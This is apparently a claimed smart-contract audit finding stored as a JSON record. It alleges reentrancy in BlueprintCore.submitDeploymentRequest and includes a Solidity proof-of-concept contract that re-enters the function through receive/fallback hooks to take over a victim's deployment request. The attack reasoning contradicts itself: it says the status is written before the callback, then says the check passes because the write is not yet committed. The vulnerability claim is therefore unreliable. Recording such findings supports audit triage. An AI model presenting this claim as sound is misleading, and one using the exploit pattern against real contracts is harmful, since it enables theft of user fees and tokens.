@@ -1,0 +1,52 @@
+{
+ "report_id": "9001",
+ "claimed_severity": "High",
+ "title": "Reentrancy in BlueprintCore.submitDeploymentRequest allows a malicious worker to re-accept the same requestID and hijack the deployment",
+ "target_contracts": [
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "submitDeploymentRequest",
+  "submitProofOfDeployment",
+  "createProjectIDAndDeploymentRequest",
+  "createAgentWithNFT",
+  "createAgentWithToken",
+  "updateWorkerDeploymentConfigCommon"
+ ],
+ "preconditions": [
+  "A deployment request exists with requestDeploymentStatus[requestID].status == Status.Issued (created via createProjectIDAndDeploymentRequest() or createAgentWithNFT() with workerAddress == dummyAddress)",
+  "No whitelist or worker registration check exists on the submitDeploymentRequest path",
+  "The attacker contract implements a fallback/receive hook that re-enters submitDeploymentRequest() with the same (projectId, requestID)",
+  "A victim user has created a deployment request still in Status.Issued and open to be picked up by any worker",
+  "The attacker can front-run or race the honest worker's submitDeploymentRequest() transaction in the mempool"
+ ],
+ "attacker_capabilities": [
+  "Deploy and control an arbitrary contract (ReentrantWorker) that can call submitDeploymentRequest()",
+  "Re-enter submitDeploymentRequest() via a fallback/receive hook during the acceptance flow",
+  "Front-run honest workers in the mempool",
+  "Call submitProofOfDeployment() with an arbitrary proofBase64 once recorded as deployWorkerAddr"
+ ],
+ "attack_steps": [
+  "Victim calls createProjectIDAndDeploymentRequest(projectId, base64Proposal, serverURL) (or createAgentWithNFT), creating requestID with status == Status.Issued and deployWorkerAddr == address(0)",
+  "Attacker deploys ReentrantWorker and calls attack(projectId, requestID)",
+  "ReentrantWorker.attack() calls blueprint.submitDeploymentRequest(projectId, requestID)",
+  "Inside the outer call, the contract sets status = Status.Pickup and deployWorkerAddr = attacker, then performs the acceptance interaction with the worker, invoking ReentrantWorker's fallback",
+  "The fallback re-enters submitDeploymentRequest(projectId, requestID); because the outer state write has not been committed, the status != Status.Pickup check passes again and the attacker is recorded as deployWorkerAddr a second time",
+  "The attacker exclusively controls deployWorkerAddr for the request, calls submitProofOfDeployment() with an arbitrary proofBase64, and can access updateWorkerDeploymentConfigCommon()-adjacent flows as the recorded worker",
+  "Any honest worker that subsequently calls submitDeploymentRequest() reverts with 'requestID already picked by another worker, try a different requestID'"
+ ],
+ "claimed_impact": "The attacker hijacks the deployment assignment by re-entering submitDeploymentRequest and becoming the recorded deployWorkerAddr, then submits a fraudulent proof of deployment. Honest workers are permanently blocked from picking up the request with no cancellation mechanism, and the victim loses the CREATE_AGENT_OP fee or locked NFT tokenId for a deployment now controlled by the attacker.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// test/ReentrancyPoC.t.sol\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {BlueprintV5} from \"../src/BlueprintV5.sol\";\n\ncontract ReentrantWorker {\n    BlueprintV5 public blueprint;\n    bytes32 public projectId;\n    bytes32 public requestID;\n    uint256 public reentryCount;\n\n    constructor(BlueprintV5 _blueprint) {\n        blueprint = _blueprint;\n    }\n\n    function attack(bytes32 _projectId, bytes32 _requestID) external {\n        projectId = _projectId;\n        requestID = _requestID;\n        blueprint.submitDeploymentRequest(projectId, requestID);\n    }\n\n    // Acceptance callback re-enters the acceptance flow\n    receive() external payable {\n        if (reentryCount < 1) {\n            reentryCount++;\n            blueprint.submitDeploymentRequest(projectId, requestID);\n        }\n    }\n\n    fallback() external payable {\n        if (reentryCount < 1) {\n            reentryCount++;\n            blueprint.submitDeploymentRequest(projectId, requestID);\n        }\n    }\n}\n\ncontract ReentrancyPoC is BlueprintTest {\n    function test_reentrancy_hijacks_deployment_request() public {\n        // 1. Victim creates an open deployment request\n        vm.prank(address(0xBEEF));\n        bytes32 requestID = blueprint.createProjectIDAndDeploymentRequest(\n            projectId, \"base64Proposal\", \"https://server.example\"\n        );\n\n        // 2. Attacker contract re-enters during acceptance\n        ReentrantWorker attacker = new ReentrantWorker(blueprint);\n        attacker.attack(projectId, requestID);\n\n        // 3. Attacker is recorded as the worker and the request is consumed\n        (BlueprintCore.Status status, address deployWorkerAddr) =\n            blueprint.requestDeploymentStatus(requestID);\n        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup));\n        assertEq(deployWorkerAddr, address(attacker));\n        assertEq(attacker.reentryCount(), 1);\n\n        // 4. Honest worker can no longer accept the request\n        vm.prank(workerAddress);\n        vm.expectRevert(\"requestID already picked by another worker, try a different requestID\");\n        blueprint.submitDeploymentRequest(projectId, requestID);\n    }\n}",
+ "report_functions": [
+  "createAgentWithNFT",
+  "createAgentWithToken",
+  "createProjectIDAndDeploymentRequest",
+  "initialize",
+  "submitDeploymentRequest",
+  "submitProofOfDeployment",
+  "updateWorkerDeploymentConfigCommon"
+ ]
+}
